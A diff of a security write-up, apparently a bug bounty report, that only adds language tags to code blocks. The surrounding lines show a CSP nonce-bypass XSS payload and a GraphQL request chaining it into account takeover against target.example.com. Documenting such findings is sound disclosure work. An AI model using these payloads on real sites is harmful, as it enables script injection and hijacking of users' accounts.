@@ -62,7 +62,7 @@ https://target.example.com/';alert(document.domain);//
 
 #### Step 2: Full CSP Nonce Bypass Payload
 
-```
+```text
 https://target.example.com/';location.href='foo://a';s=document.createElement('script');s.nonce=document.getElementsByTagName('script').item(1).nonce;s.innerText=String.fromCharCode(102)+String.fromCharCode(101)+...;document.head.appendChild(s);//
 ```
 
@@ -187,7 +187,7 @@ document.head.appendChild(s);
 
 **POC — Full ATO Chain (Variant 1):**
 
-```
+```http
 POST /graphql HTTP/1.1
 {"query": "mutation { updateReturnUrl(url: \"https://target.example.com/';location.href='foo://a';s=document.createElement('script');s.nonce=document.getElementsByTagName('script').item(1).nonce;s.innerText=String.fromCharCode(102)+...;document.head.appendChild(s);//\") { success } }"}
 ```
